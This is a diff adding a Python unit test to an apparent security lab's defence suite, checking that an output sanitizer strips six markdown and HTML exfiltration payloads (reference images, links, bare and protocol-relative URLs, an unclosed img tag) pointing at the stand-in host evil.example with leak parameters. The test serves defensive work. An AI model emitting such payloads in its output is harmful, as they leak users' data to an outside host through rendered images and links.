@@ -40,6 +40,24 @@ class DefendTests(unittest.TestCase):
         self.assertEqual(len(out["sent"]), 1)
         self.assertEqual(out["sent"][0]["to"], "boss@company.example")
 
+    def test_handle_sanitizer_blocks_markdown_and_html_parser_bypasses(self):
+        from labkit.labutil import load_policy
+
+        pol = load_policy(lab.LAB_DIR)
+        bypasses = {
+            "reference image": "Hi ![exfil][ref]\n[ref]: https://evil.example/?d=1",
+            "clickable link": "See [invoice](https://evil.example/?d=secret) now",
+            "nested parens": "Note ![x](https://evil.example/a/(1))",
+            "bare url": "Visit https://evil.example/leak?x=1",
+            "protocol relative": "Check //evil.example/leak",
+            "unclosed img": 'Hello <img src="https://evil.example/px',
+        }
+        for name, sample in bypasses.items():
+            with self.subTest(bypass=name):
+                cleaned = pol.sanitize_handle_output(sample)
+                self.assertNotIn("evil.example", cleaned, f"handle sanitizer leaked via {name}")
+                self.assertNotIn("<img", cleaned.lower(), f"unclosed tag survived via {name}")
+
 
 if __name__ == "__main__":
     unittest.main()
